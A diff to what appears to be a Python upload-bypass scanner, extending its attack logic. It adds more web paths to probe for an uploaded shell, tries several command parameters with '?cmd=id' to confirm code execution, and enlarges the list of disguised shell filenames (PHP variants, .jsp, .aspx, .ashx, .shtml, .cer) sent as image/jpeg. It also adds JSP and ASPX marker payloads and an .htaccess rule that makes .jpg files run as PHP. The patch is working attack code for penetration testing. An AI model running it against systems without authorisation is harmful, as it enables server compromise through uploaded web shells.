@@ -212,18 +212,23 @@ def check_execution(session: requests.Session, url: str, shell_path: str,
         urljoin(url, f"/uploads/{shell_path}"),
         urljoin(url, f"/files/{shell_path}"),
         urljoin(url, f"/media/{shell_path}"),
+        urljoin(url, f"/tmp/{shell_path}"),
+        urljoin(url, f"/assets/{shell_path}"),
+        urljoin(url, f"/uploads/{shell_path.lstrip('/')}"),
     ]
     for check_url in dict.fromkeys(urls_to_check):
         try:
             r = session.get(check_url, verify=False, timeout=8)
             text = r.text or ""
             if probe_id in text:
-                if "<?php" in text or "<?=" in text:
+                if "<?php" in text or "<?=" in text or "<%" in text:
                     return "source", check_url
                 return "executed", check_url
-            r2 = session.get(f"{check_url}?cmd=id", verify=False, timeout=8)
-            if re.search(r"uid=\d+", r2.text or ""):
-                return "executed", check_url
+            for param in ("cmd", "c", "exec", "command", "0"):
+                r2 = session.get(f"{check_url}?{param}=id", verify=False,
+                                 timeout=8)
+                if re.search(r"uid=\d+", r2.text or ""):
+                    return "executed", check_url
         except Exception:
             pass
     return None, None
@@ -244,7 +249,7 @@ def _uploaded_path(resp):
                 value = inner.get(key)
                 if isinstance(value, str) and value.startswith("/"):
                     return value
-    m = re.search(r'["\'](/?[^"\']+\.(?:php\d?|phtml|phar))["\']',
+    m = re.search(r'["\'](/?[^"\']+\.(?:php\d?|phtml|pht|phar|jspx?|aspx?|ashx))["\']',
                   resp.text or "", re.I)
     return m.group(1) if m else None
 
@@ -269,6 +274,17 @@ def test_mime_bypass(url: str, session: requests.Session, field: str = "file",
         ("shell.php5",        "image/jpeg",          "php5 extension"),
         ("shell.php7",        "image/jpeg",          "php7 extension"),
         ("shell.phtml",       "image/jpeg",          ".phtml extension"),
+        ("shell.pht",         "image/jpeg",          ".pht extension"),
+        ("shell.phar",        "image/jpeg",          ".phar extension"),
+        ("shell.phps",        "image/jpeg",          ".phps extension"),
+        ("shell.phtm",        "image/jpeg",          ".phtm extension"),
+        ("shell.shtml",       "image/jpeg",          ".shtml extension"),
+        ("shell.cer",         "image/jpeg",          ".cer extension"),
+        ("shell.asa",         "image/jpeg",          ".asa extension"),
+        ("shell.jsp",         "image/jpeg",          ".jsp extension"),
+        ("shell.jspx",        "image/jpeg",          ".jspx extension"),
+        ("shell.aspx",        "image/jpeg",          ".aspx extension"),
+        ("shell.ashx",        "image/jpeg",          ".ashx extension"),
         ("shell.pHp",         "image/jpeg",          "Mixed case .pHp"),
         ("shell.PHP",         "image/jpeg",          "Uppercase .PHP"),
         ("shell.php ",        "image/jpeg",          "Trailing space in filename"),
@@ -280,7 +296,12 @@ def test_mime_bypass(url: str, session: requests.Session, field: str = "file",
 
     for filename, ct, desc in bypass_cases:
         content = php_payload
-        if ".htaccess" in filename:
+        if ".jsp" in filename:
+            content = f'<% out.print("PWNED_{probe_id}"); %>'.encode()
+        elif ".aspx" in filename or ".ashx" in filename:
+            content = (f'<%@ Page Language="C#" %>'
+                       f'<% Response.Write("PWNED_{probe_id}"); %>').encode()
+        elif ".htaccess" in filename:
             content = b"AddType application/x-httpd-php .jpg\n"
 
         r = try_upload(url, session, filename, content, ct, field=field)
